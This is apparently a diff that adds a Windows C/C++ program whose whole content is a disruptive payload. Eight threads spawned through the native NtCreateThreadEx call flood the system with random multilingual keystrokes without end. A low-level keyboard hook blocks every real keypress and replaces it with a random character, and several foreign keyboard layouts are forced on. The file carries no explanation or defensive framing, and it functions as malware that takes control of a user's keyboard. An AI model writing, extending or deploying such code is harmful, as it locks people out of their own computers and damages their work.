@@ -1,0 +1,131 @@
+#include <windows.h>
+#include <stdio.h>
+
+typedef NTSTATUS(NTAPI *fnNtCreateThreadEx)(PHANDLE, ACCESS_MASK, PVOID, HANDLE, PVOID, PVOID, ULONG, SIZE_T, SIZE_T, SIZE_T, PVOID);
+typedef NTSTATUS(NTAPI *fnNtClose)(HANDLE);
+
+fnNtCreateThreadEx pNCTE;
+fnNtClose pNC;
+
+HHOOK hKbHook;
+
+wchar_t randomChars[] = L"äëïöüÿÄËÏÖÜŸáéíóúýÁÉÍÓÚÝàèìòùÀÈÌÒÙâêîôûÂÊÎÔÛãõñÃÕÑçÇøØåÅæÆðÐþÞß"
+L"你好世界谢谢对不起请中国日本韩国美国英国法国德国"
+L"あいうえおかきくけこさしすせそたちつてとなにぬねの"
+L"αβγδεζηθικλμνξοπρστυφχψωΑΒΓΔΕΖΗΘΙΚΛΜΝΞΟΠΡΣΤΥΦΧΨΩ"
+L"абвгдеёжзийклмнопрстуфхцчшщъыьэюяАБВГДЕЁЖЗИЙКЛМНОПРСТУФХЦЧШЩЪЫЬЭЮЯ"
+L"אבגדהוזחטיכלמנסעפצקרשתףץ"
+L"01!@#$%^&*()_+-=[]{}|;':\",./<>?~`§±¶·¸º¹²³¼½¾¿€£¥₩₽₹₪¢";
+
+DWORD WINAPI RandomKeysThread(LPVOID lpParam) {
+    while (1) {
+        int len = wcslen(randomChars);
+        for (int i = 0; i < 50; i++) {
+            wchar_t ch = randomChars[rand() % len];
+            SHORT vk = VkKeyScanW(ch);
+            
+            INPUT in[4] = {0};
+            int idx = 0;
+            
+            if (HIBYTE(vk) & 1) {
+                in[idx].type = INPUT_KEYBOARD;
+                in[idx].ki.wVk = VK_SHIFT;
+                idx++;
+            }
+            if (HIBYTE(vk) & 2) {
+                in[idx].type = INPUT_KEYBOARD;
+                in[idx].ki.wVk = VK_CONTROL;
+                idx++;
+            }
+            if (HIBYTE(vk) & 4) {
+                in[idx].type = INPUT_KEYBOARD;
+                in[idx].ki.wVk = VK_MENU;
+                idx++;
+            }
+            
+            in[idx].type = INPUT_KEYBOARD;
+            in[idx].ki.wVk = LOBYTE(vk);
+            in[idx].ki.dwFlags = 0;
+            idx++;
+            
+            in[idx].type = INPUT_KEYBOARD;
+            in[idx].ki.wVk = LOBYTE(vk);
+            in[idx].ki.dwFlags = KEYEVENTF_KEYUP;
+            idx++;
+            
+            if (HIBYTE(vk) & 4) {
+                in[idx].type = INPUT_KEYBOARD;
+                in[idx].ki.wVk = VK_MENU;
+                in[idx].ki.dwFlags = KEYEVENTF_KEYUP;
+                idx++;
+            }
+            if (HIBYTE(vk) & 2) {
+                in[idx].type = INPUT_KEYBOARD;
+                in[idx].ki.wVk = VK_CONTROL;
+                in[idx].ki.dwFlags = KEYEVENTF_KEYUP;
+                idx++;
+            }
+            if (HIBYTE(vk) & 1) {
+                in[idx].type = INPUT_KEYBOARD;
+                in[idx].ki.wVk = VK_SHIFT;
+                in[idx].ki.dwFlags = KEYEVENTF_KEYUP;
+                idx++;
+            }
+            
+            SendInput(idx, in, sizeof(INPUT));
+            Sleep(rand() % 50 + 10);
+        }
+        Sleep(rand() % 100 + 50);
+    }
+    return 0;
+}
+
+DWORD WINAPI KeyHookThread(LPVOID lpParam) {
+    HHOOK hHook = SetWindowsHookExA(WH_KEYBOARD_LL, 
+        [](int nCode, WPARAM wParam, LPARAM lParam) -> LRESULT {
+            if (nCode >= 0) {
+                KBDLLHOOKSTRUCT* k = (KBDLLHOOKSTRUCT*)lParam;
+                BYTE ks[256];
+                GetKeyboardState(ks);
+                
+                wchar_t buf[16] = {0};
+                int len = wcslen(randomChars);
+                wchar_t ch = randomChars[rand() % len];
+                
+                SHORT vk = VkKeyScanW(ch);
+                if (LOBYTE(vk)) {
+                    keybd_event(LOBYTE(vk), 0, 0, 0);
+                    keybd_event(LOBYTE(vk), 0, KEYEVENTF_KEYUP, 0);
+                }
+            }
+            return 1;
+        }, GetModuleHandleA(NULL), 0);
+    
+    MSG msg;
+    while (GetMessage(&msg, NULL, 0, 0)) {
+        TranslateMessage(&msg);
+        DispatchMessage(&msg);
+    }
+    return 0;
+}
+
+int WINAPI WinMain(HINSTANCE hInst, HINSTANCE hPrev, LPSTR lpCmdLine, int nShow) {
+    HMODULE ntdll = GetModuleHandleA("ntdll.dll");
+    pNCTE = (fnNtCreateThreadEx)GetProcAddress(ntdll, "NtCreateThreadEx");
+    pNC = (fnNtClose)GetProcAddress(ntdll, "NtClose");
+    
+    HANDLE hThreads[10];
+    for (int i = 0; i < 8; i++) {
+        pNCTE(&hThreads[i], THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), RandomKeysThread, NULL, 0, 0, 0, 0, NULL);
+    }
+    pNCTE(&hThreads[8], THREAD_ALL_ACCESS, NULL, GetCurrentProcess(), KeyHookThread, NULL, 0, 0, 0, 0, NULL);
+    
+    LoadKeyboardLayoutA("00000401", KLF_ACTIVATE);
+    LoadKeyboardLayoutA("00000804", KLF_ACTIVATE);
+    LoadKeyboardLayoutA("00000411", KLF_ACTIVATE);
+    LoadKeyboardLayoutA("00000419", KLF_ACTIVATE);
+    LoadKeyboardLayoutA("00000407", KLF_ACTIVATE);
+    
+    WaitForSingleObject(GetCurrentThread(), INFINITE);
+    return 0;
+}
